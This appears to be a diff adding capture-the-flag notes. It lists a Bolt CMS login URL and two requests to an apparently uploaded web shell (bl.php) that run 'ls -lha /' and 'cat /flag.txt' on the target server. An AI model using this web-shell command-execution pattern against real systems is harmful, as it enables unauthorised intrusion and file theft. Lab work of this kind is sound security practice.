@@ -1,0 +1,5 @@
+http://34.179.142.63:32282/bolt/login
+
+view-source:http://34.179.142.63:32282/files/bl.php?c89f0a0141&cmd=ls%20-lha%20/
+
+view-source:http://34.179.142.63:32282/files/bl.php?c89f0a0141&cmd=cat%20/flag.txt
